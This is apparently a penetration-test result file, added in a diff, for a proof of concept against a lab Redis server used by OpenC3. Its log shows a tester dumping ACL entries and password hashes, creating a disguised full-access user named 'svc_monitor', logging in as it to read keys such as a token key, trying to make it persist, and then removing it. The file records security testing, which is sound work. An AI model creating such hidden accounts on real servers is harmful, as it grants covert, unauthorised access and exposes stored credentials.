@@ -1,0 +1,114 @@
+{
+  "poc_id": "POC-02",
+  "poc_name": "Redis ACL Hidden Backdoor User Creation",
+  "mitre_attack": "T1136, T1098",
+  "target": "172.18.0.3:6379",
+  "timestamp": "2026-04-07T20:07:33.517333",
+  "steps": [
+    {
+      "step": 1,
+      "action": "Connect",
+      "result": "SUCCESS"
+    },
+    {
+      "step": 2,
+      "action": "ACL LIST (before)",
+      "result": "SUCCESS",
+      "users": [
+        "admin",
+        "default",
+        "hacker",
+        "healthcheck",
+        "openc3",
+        "scriptrunner"
+      ],
+      "acl_entries": [
+        "user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+        "user default off sanitize-payload resetchannels -@all",
+        "user hacker on sanitize-payload #a109e36947ad56de1dca1cc49f0ef8ac9ad9a7b1aa0df41fb3c4cb73c1ff01ea ~* resetchannels +@all",
+        "user healthcheck on nopass sanitize-payload resetchannels -@all +cluster|info +ping",
+        "user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+        "user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection"
+      ]
+    },
+    {
+      "step": 4,
+      "action": "ACL SETUSER (create backdoor)",
+      "result": "SUCCESS",
+      "username": "svc_monitor",
+      "permissions": "allkeys allchannels +@all"
+    },
+    {
+      "step": 5,
+      "action": "Verify backdoor user",
+      "result": "SUCCESS",
+      "users_after": [
+        "admin",
+        "default",
+        "hacker",
+        "healthcheck",
+        "openc3",
+        "scriptrunner",
+        "svc_monitor"
+      ],
+      "backdoor_details": "['flags', ['on', 'sanitize-payload'], 'passwords', ['ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86'], 'commands', '+@all', 'keys', '~*', 'channels', '&*', 'selectors', []]"
+    },
+    {
+      "step": 6,
+      "action": "Login as backdoor user",
+      "result": "SUCCESS",
+      "whoami": "svc_monitor",
+      "keys_accessible": 20,
+      "sample_keys": [
+        "DEFAULT__openc3_plugins",
+        "DEFAULT__openc3_targets",
+        "openc3_news",
+        "DEFAULT__openc3tlm__INST__allitems",
+        "DEFAULT__openc3tlm__UNKNOWN",
+        "DEFAULT__openc3tlm__INST2__allitems",
+        "openc3_microservices",
+        "OPENC3__TOKEN",
+        "DEFAULT__openc3cmd__UNKNOWN",
+        "DEFAULT__openc3tlm__CFS"
+      ]
+    },
+    {
+      "step": 7,
+      "action": "ACL SAVE",
+      "result": "There was an error trying to save the ACLs. Please check the server logs for more information"
+    }
+  ],
+  "success": true,
+  "artifacts": [],
+  "log": [
+    "[2026-04-07 20:07:33.517] ============================================================",
+    "[2026-04-07 20:07:33.517] POC-02: Redis ACL 隱藏後門使用者",
+    "[2026-04-07 20:07:33.517] ============================================================",
+    "[2026-04-07 20:07:33.517] \n[STEP 1] 連線到 Redis...",
+    "[2026-04-07 20:07:33.519] [INFO] PING denied for 'admin', trying ACL WHOAMI...",
+    "[2026-04-07 20:07:33.519] [SUCCESS] Connected as 'admin'",
+    "[2026-04-07 20:07:33.519] \n[STEP 2] 列舉現有 ACL 使用者 / Dumping existing ACL...",
+    "[2026-04-07 20:07:33.519] [SUCCESS] Found 6 users: ['admin', 'default', 'hacker', 'healthcheck', 'openc3', 'scriptrunner']",
+    "[2026-04-07 20:07:33.519] \n[STEP 3] 確認當前使用者權限 / Checking current permissions...",
+    "[2026-04-07 20:07:33.520] [INFO] WHOAMI: User admin has no permissions to run the 'acl|whoami' command",
+    "[2026-04-07 20:07:33.520] \n[STEP 4] 建立隱藏後門使用者 / Creating hidden backdoor user...",
+    "[2026-04-07 20:07:33.520] [SUCCESS] ACL SETUSER result: OK",
+    "[2026-04-07 20:07:33.520] \n[STEP 5] 驗證後門使用者 / Verifying backdoor user...",
+    "[2026-04-07 20:07:33.520] [SUCCESS] Users after injection: ['admin', 'default', 'hacker', 'healthcheck', 'openc3', 'scriptrunner', 'svc_monitor']",
+    "[2026-04-07 20:07:33.520] [SUCCESS] Backdoor user details: ['flags', ['on', 'sanitize-payload'], 'passwords', ['ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86'], 'commands', '+@all', 'keys', '~*', 'channels', '&*', 'selectors', []]",
+    "[2026-04-07 20:07:33.520] \n[STEP 6] 使用後門帳號登入 / Logging in as backdoor user...",
+    "[2026-04-07 20:07:33.521] [SUCCESS] 後門帳號登入成功！ / Backdoor login succeeded!",
+    "[2026-04-07 20:07:33.521] [SUCCESS] Logged in as: svc_monitor",
+    "[2026-04-07 20:07:33.521] [SUCCESS] Write proof: backdoor_user_has_full_access_1775563653",
+    "[2026-04-07 20:07:33.521] [SUCCESS] Can access 20 keys (sample: ['DEFAULT__openc3_plugins', 'DEFAULT__openc3_targets', 'openc3_news', 'DEFAULT__openc3tlm__INST__allitems', 'DEFAULT__openc3tlm__UNKNOWN'])",
+    "[2026-04-07 20:07:33.521] \n[STEP 7] 嘗試 ACL SAVE 持久化 / Attempting ACL SAVE...",
+    "[2026-04-07 20:07:33.521] [INFO] ACL SAVE: There was an error trying to save the ACLs. Please check the server logs for more information (may need admin)",
+    "[2026-04-07 20:07:33.521] \n[STEP 8] 清除後門使用者 / Cleaning up...",
+    "[2026-04-07 20:07:33.521] [SUCCESS] Backdoor user 'svc_monitor' removed",
+    "[2026-04-07 20:07:33.521] \n============================================================",
+    "[2026-04-07 20:07:33.521] [RESULT] POC-02 成功 / SUCCESS",
+    "[2026-04-07 20:07:33.521] [PROOF] 可建立隱藏後門使用者並獲得完整存取權限",
+    "[2026-04-07 20:07:33.521] [PROOF] Can create hidden backdoor user with full access",
+    "[2026-04-07 20:07:33.521] ============================================================"
+  ]
+}
